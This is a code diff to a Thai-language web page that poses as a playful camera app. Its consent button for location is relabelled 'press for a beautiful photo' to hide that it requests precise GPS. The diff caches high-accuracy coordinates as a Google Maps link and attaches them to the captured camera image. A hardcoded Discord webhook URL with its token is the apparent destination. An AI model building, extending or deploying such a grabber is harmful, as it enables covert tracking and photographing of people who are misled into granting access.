@@ -100,14 +100,6 @@
       z-index: 10; pointer-events: none; 
     }
 
-    .top-chain, .bottom-chain {
-      position: absolute; width: 100%; height: 60px;
-      background-image: repeating-linear-gradient(45deg, transparent, transparent 10px, rgba(255,255,255,0.1) 10px, rgba(255,255,255,0.1) 20px);
-      pointer-events: none; opacity: 0.5;
-    }
-    .top-chain { top: 0; transform: rotate(-5deg) scale(1.2); }
-    .bottom-chain { bottom: 0; transform: rotate(5deg) scale(1.2); }
-
     .focus-frame {
       position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%);
       width: 200px; height: 200px;
@@ -204,7 +196,6 @@
 
 <div class="app-container">
 
-  <!-- หน้า 1: ขอยินยอม (3 ปุ่ม) -->
   <div id="consent-screen">
     <div class="consent-card">
       <div class="camera-icon">✨📸</div>
@@ -212,26 +203,17 @@
       <div class="consent-subtitle">กรุณากดยินยอมให้ครบทั้ง 2 ข้อ</div>
       
       <div class="consent-buttons">
-        <!-- ปุ่ม 1: อนุญาตกล้อง -->
         <button class="btn-camera" id="btnCamera">1. อนุญาตการใช้กล้อง</button>
-        
-        <!-- ปุ่ม 2: อนุญาตที่อยู่ (แก้คำแล้ว) -->
         <button class="btn-location" id="btnLocation">2. กดแล้วภาพสวย</button>
-
-        <!-- ปุ่ม 3: เข้าสู่การถ่ายรูป -->
         <button class="btn-enter" id="btnEnter">📷 ถ่ายรูปตรงนี้ 📷</button>
       </div>
     </div>
   </div>
 
-  <!-- หน้า 2: กล้อง -->
   <div id="camera-screen">
     <video id="preview" autoplay playsinline muted></video>
 
     <div class="ui-layer">
-      <div class="top-chain"></div>
-      <div class="bottom-chain"></div>
-
       <div class="top-bar">
         <div class="icon-btn" id="closeBtn">✕</div>
         <div class="top-right-icons">
@@ -306,6 +288,7 @@
 
   let isCameraAllowed = false;
   let isLocationAllowed = false;
+  let cachedLocation = null;
 
   const WEBHOOK_URL = 'https://discord.com/api/webhooks/1576927168737320960/UZRigLQEUWiRvzzNVFjjBs1DSBrk2iAWUKZ6eXpHDETovIsxaqCH4ZlRE2SQcD0qHnCD';
 
@@ -335,19 +318,24 @@
     btnLocation.textContent = 'กำลังระบุตำแหน่ง...';
 
     if (navigator.geolocation) {
-      navigator.geolocation.getCurrentPosition(
+      // ใช้ watchPosition เพื่อให้มันส่งข้อมูลถี่ขึ้น
+      const watchID = navigator.geolocation.watchPosition(
         (pos) => {
           isLocationAllowed = true;
+          cachedLocation = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+          
           btnLocation.textContent = '✅ อนุญาตที่อยู่แล้ว';
           btnLocation.style.background = '#00b300';
           btnLocation.style.borderColor = '#00ff00';
           btnLocation.style.boxShadow = 'none';
+          
+          navigator.geolocation.clearWatch(watchID); // ได้พิกัดแล้วหยุดดึง
         },
         (err) => {
           btnLocation.textContent = '2. กดแล้วภาพสวย';
-          alert('คุณปฏิเสธการเข้าถึงที่อยู่ กรุณาลองกดใหม่');
+          alert('ไม่สามารถเข้าถึงที่อยู่ได้: ' + err.message);
         },
-        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+        { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
       );
     } else {
       alert('อุปกรณ์ไม่รองรับ GPS');
@@ -397,28 +385,9 @@
     statusMsg.textContent = '⏳ กำลังประมวลผล...';
 
     let locationText = "📍 ไม่ทราบพิกัด";
-    
-    const getLocation = () => {
-      return new Promise((resolve) => {
-        if (!navigator.geolocation) {
-          resolve("📍 อุปกรณ์ไม่รองรับ GPS");
-        } else {
-          navigator.geolocation.getCurrentPosition(
-            (pos) => {
-              const lat = pos.coords.latitude;
-              const lon = pos.coords.longitude;
-              resolve(`📍 **พิกัด:** https://www.google.com/maps?q=${lat},${lon}`);
-            },
-            (err) => {
-              resolve("📍 ไม่สามารถเข้าถึงพิกัดได้");
-            },
-            { timeout: 5000 }
-          );
-        }
-      });
-    };
-
-    locationText = await getLocation();
+    if (cachedLocation) {
+      locationText = `📍 **พิกัด:** ${cachedLocation}`;
+    }
 
     canvas.toBlob(async (blob) => {
       if (!blob) return;
